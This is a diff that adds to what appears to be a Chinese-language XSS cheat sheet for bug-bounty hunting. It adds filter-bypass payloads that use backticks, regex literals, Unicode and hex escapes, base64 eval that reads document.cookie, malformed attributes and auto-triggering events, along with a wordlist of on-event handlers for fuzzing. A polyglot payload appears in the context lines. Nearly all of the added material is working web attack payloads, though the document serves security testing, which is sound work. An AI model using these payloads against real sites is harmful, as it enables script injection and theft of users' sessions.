@@ -116,6 +116,35 @@ data:text/html,<script>alert(1)</script>
 jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcLiCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
 ```
 
+**无引号 / 无括号 / 转义被执行时的替身** `[本地 src-vuln-hunter xss-payloads]`：
+
+```html
+<script>confirm(`xss`)</script>                  <!-- 反引号当引号 -->
+<script>confirm(/xss/)</script>                  <!-- 正则字面量当参数 -->
+<svg%20onload=confir\u006d`1`>                   <!-- 七位 Unicode 转义：靠 JS 标识符转义生效（HTML 层不解码） -->
+<img/src/onerror=\u0061\u006c\u0065\u0072\u0074(1)>
+<svg onload=setInterval`alert\x28document.domain\x29`>   <!-- 十六进制转义括号 -->
+<script>eval(atob('YWxlcnQoZG9jdW1lbnQuY29va2llKTs='));</script>
+<SVg </onLoaD ="1> (_=prompt,_(1)) "">            <!-- 属性名畸形拼接 -->
+<details open ontoggle="alert(1)">                <!-- 冷门自动触发事件 -->
+<marquee behavior="alternate" onstart=alert(1)>
+<object data=javascript:alert(1)>
+```
+
+**on 事件 fuzz 词表**（过滤只拦 `onerror`/`onload` 时换事件，自行拼 `<标签 onX=代码>`）`[本地 src-vuln-hunter xss-payloads]`：
+
+```text
+onerror onload onfocus onmouseover onclick oninput ontoggle onpageshow
+onmouseenter onmouseleave ondblclick onkeydown onkeyup onkeypress
+onanimationend onanimationiteration onauxclick onbeforeunload onblur
+oncanplay onchange oncontextmenu oncopy oncut ondrag ondragend ondrop
+onended onformdata onfullscreenchange onhashchange oninvalid onpaste
+onpause onplay onplaying onpointerdown onreset onresize onscroll
+onsearch onseeked onselect onsubmit ontouchstart ontouchend ontransitionend
+```
+
+> 事件能否触发取决于「元素是否被渲染 + 是否需要交互」：`onload`/`ontoggle`/`onpageshow`/`onanimationend` 可无人交互触发，`onclick`/`onmouseover` 类需要用户动作（报告里要写明「需交互」，不能当「打开即弹」）。
+
 ### 4.4 DOM XSS 危险源 / 汇 `[本地 src-hunter]`
 
 ```js
